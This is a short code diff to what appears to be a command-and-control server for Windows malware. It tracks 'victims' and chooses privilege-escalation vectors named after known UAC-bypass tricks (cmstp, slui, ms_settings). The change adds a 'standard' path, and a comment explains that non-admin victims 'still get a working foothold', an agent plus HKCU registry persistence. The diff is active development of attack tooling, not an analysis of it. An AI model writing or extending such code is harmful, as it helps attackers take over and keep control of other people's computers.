@@ -93,9 +93,10 @@ class BootModule:
             except (TypeError, ValueError):
                 return {"status": "error", "message": "victim_id (int) required"}
             vec = str(p.get("vector", ""))
-            if vec not in ("cmstp", "slui", "ms_settings", "direct", "none", "auto"):
+            if vec not in ("cmstp", "slui", "ms_settings", "direct", "standard",
+                           "none", "auto"):
                 return {"status": "error",
-                        "message": f"vector must be cmstp|slui|ms_settings|direct|none|auto, got {vec!r}"}
+                        "message": f"vector must be cmstp|slui|ms_settings|direct|standard|none|auto, got {vec!r}"}
             with _BOOT_LOCK:
                 ent = _BOOT_PENDING.get(vid)
                 if ent is None:
@@ -293,6 +294,11 @@ class ClientHandler(threading.Thread):
             except Exception as exc:
                 log.warning("boot matrix assess failed: %s", exc)
                 auto, regime = "none", "matrix_error"
+        if regime == "not_admin":
+            # Policy: a standard victim STILL gets a working foothold —
+            # agent + HKCU persistence need no elevation. none = operator
+            # abort only; it is no longer the not_admin outcome.
+            auto = "standard"
         with _BOOT_LOCK:
             vid = next(_BOOT_SEQ)
             entry = {"event": threading.Event(), "operator": None,
